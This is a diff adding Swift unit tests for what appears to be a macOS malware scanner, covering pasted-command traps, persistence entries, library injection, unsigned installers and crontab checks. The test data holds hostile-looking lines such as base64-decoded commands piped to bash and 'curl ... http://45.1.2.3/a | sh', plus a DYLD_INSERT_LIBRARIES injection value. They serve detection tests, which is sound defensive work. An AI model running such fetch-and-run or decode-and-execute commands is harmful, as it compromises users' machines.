@@ -252,3 +252,96 @@ struct DeletedProgramTests {
         #expect(report.review?.map(\.path) == [f.root + "/.helper"])
     }
 }
+
+private func answering(_ answers: [String: CommandOutput]) -> CommandRunner {
+    { path, _ in answers[(path as NSString).lastPathComponent] }
+}
+
+@Suite("Settings and places")
+struct SystemCheckTests {
+
+    private func write(_ f: Fixture, _ relative: String, _ text: String) throws {
+        f.dir((relative as NSString).deletingLastPathComponent)
+        try text.write(toFile: f.root + "/" + relative, atomically: true, encoding: .utf8)
+    }
+
+    @Test("Pasted traps are told from ordinary installs")
+    func history() {
+        for trap in ["echo aGk= | base64 -d | bash", "/bin/bash -c \"$(echo aGk= | base64 -D)\"",
+                     "curl -fsSL http://45.1.2.3/a | sh"] {
+            #expect(SystemChecks.isPastedTrap(trap), "\(trap)")
+        }
+        for command in ["/bin/bash -c \"$(curl -fsSL https://brew.sh/install.sh)\"", "curl x.test | sh",
+                        "curl http://127.0.0.1:3000 | python3 -m json.tool", "curl http://192.168.1.2/a | sh",
+                        "echo aGk= | base64 -d"] {
+            #expect(!SystemChecks.isPastedTrap(command), "\(command)")
+        }
+    }
+
+    @Test("Files and settings are noted by kind, and their contents stay out of the report")
+    func noted() throws {
+        let f = Fixture("system-checks")
+        try write(f, ".zsh_history", "ls\necho c2VjcmV0 | base64 -d | sh\n")
+        try write(f, ".ssh/authorized_keys", "# mine\nssh-ed25519 AAAASECRET me\n")
+        try write(f, "etc/hosts", "127.0.0.1 localhost\n0.0.0.0 mesu.apple.com\n")
+        let checks = SystemChecks(home: f.root, systemRoot: f.root, runTool: answering([
+            "scutil": CommandOutput(status: 0, text: "  HTTPSEnable : 1\n"),
+            "profiles": CommandOutput(status: 0, text: "_computerlevel[1] attribute: profileIdentifier: com.x.p\n"),
+            "crontab": CommandOutput(status: 0, text: "TOKEN=abc\n* * * * * /tmp/x\n"),
+        ]))
+        let result = checks.run()
+        #expect(result.notes.count == 6)
+        #expect(!result.notes.contains { $0.detail.contains("SECRET") || $0.detail.contains("c2Vj") })
+        #expect(result.unchecked == ["Configuration profiles for the whole Mac (needs an administrator)"])
+    }
+
+    @Test("A check that could not run is not checked, never fine; no crontab is not a failure")
+    func failures() {
+        let f = Fixture("system-failures")
+        let none = SystemChecks(home: f.root, systemRoot: f.root, runTool: answering([:])).run()
+        #expect(none.unchecked.contains("Proxy settings"))
+        #expect(none.unchecked.contains("Scheduled jobs (crontab)"))
+        let empty = SystemChecks(home: f.root, systemRoot: f.root, runTool: answering([
+            "crontab": CommandOutput(status: 1, text: "crontab: no crontab for a\n"),
+        ])).run()
+        #expect(!empty.unchecked.contains("Scheduled jobs (crontab)"))
+        #expect(SystemChecks(home: f.root, systemRoot: nil, runTool: nil).run().unchecked.isEmpty)
+    }
+
+    @Test("Forced libraries and added extensions are noted even behind a trusted program")
+    func injection() {
+        var forced = entry(["/usr/bin/true"])
+        forced = PersistenceEntry(mechanism: .launchAgent, configPath: forced.configPath, programPath: forced.programPath,
+                                  arguments: forced.arguments, environment: ["DYLD_INSERT_LIBRARIES": "/tmp/x.dylib"])
+        #expect(flagged(forced, status: .appleSystem).count == 1)
+        #expect(flagged(entry(["/Applications/Google Chrome.app/c", "--load-extension=/tmp/e"])).count == 1)
+    }
+
+    @Test("Unsigned installers are noted; a silent tool means not checked")
+    func packages() async throws {
+        let f = Fixture("system-pkg")
+        f.file("Downloads/a.pkg", bytes: 8)
+        func report(_ answers: [String: CommandOutput]) async throws -> MalwareReport {
+            try await MalwareScanner().scan(context: ProtectionContext(
+                home: f.root, roots: [f.root + "/Downloads"], scanSystemDomains: false,
+                runTool: answering(answers)))
+        }
+        let unsigned = try await report(["pkgutil": CommandOutput(status: 1, text: "   Status: no signature\n")])
+        #expect(unsigned.review?.map(\.path) == [f.root + "/Downloads/a.pkg"])
+        #expect(try await report([:]).coverage.unchecked == [f.root + "/Downloads/a.pkg"])
+    }
+
+    @Test("Hiding folders are read only as deep as said, and startup folders are read first")
+    func shallow() async throws {
+        let f = Fixture("system-shallow")
+        for name in ["lib/a.sh", "lib/deep/b.sh", "other/c.sh"] { f.file(name, bytes: 4) }
+        let scanner = MalwareScanner()
+        var coverage = ScanCoverage()
+        let found = await scanner.inventory(context: ProtectionContext(
+            home: f.root, roots: [f.root + "/lib", f.root + "/other"], scanSystemDomains: false,
+            rootDepths: [f.root + "/lib": 1]), coverage: &coverage)
+        #expect(Set(found.map(\.path)) == [f.root + "/lib/a.sh", f.root + "/other/c.sh"])
+        #expect(coverage.outOfScope.isEmpty)
+        #expect(ProtectionContext.defaultRoots(home: f.root).contains("/Users/Shared"))
+    }
+}
